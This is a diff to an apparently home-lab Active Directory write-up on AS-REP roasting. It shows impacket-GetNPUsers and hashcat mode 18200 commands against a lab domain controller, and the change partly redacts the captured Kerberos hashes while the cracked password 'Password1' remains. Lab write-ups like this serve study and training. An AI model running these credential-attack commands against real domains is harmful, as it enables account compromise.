@@ -20,7 +20,7 @@ impacket-GetNPUsers corp.local/ -dc-ip 192.168.91.129 -usersfile users.txt -no-p
 
 We successfully retrieved the hash:
 
-$krb5asrep$23$asrep.user@CORP.LOCAL:b69421478795368d...
+$krb5asrep$23$asrep.user@CORP.LOCAL:b6942[redacted]...
 
 ![AS-REP-HASH](../screenshots/as-rep-hash.png)
 
@@ -40,7 +40,7 @@ hashcat -m 18200 as-rep-hash.txt /usr/share/wordlists/rockyou.txt
 
 We successfully cracked the password:
 
-$krb5asrep$23$asrep.user@CORP.LOCAL:0d05dfa801470432092eeafa53449576$: **Password1**
+$krb5asrep$23$asrep.user@CORP.LOCAL:0d05[redacted]...$: **Password1**
 &nbsp;
 
 ![AS-REP-HASH-CRACKED](../screenshots/as-rep-hash-cracked.png)
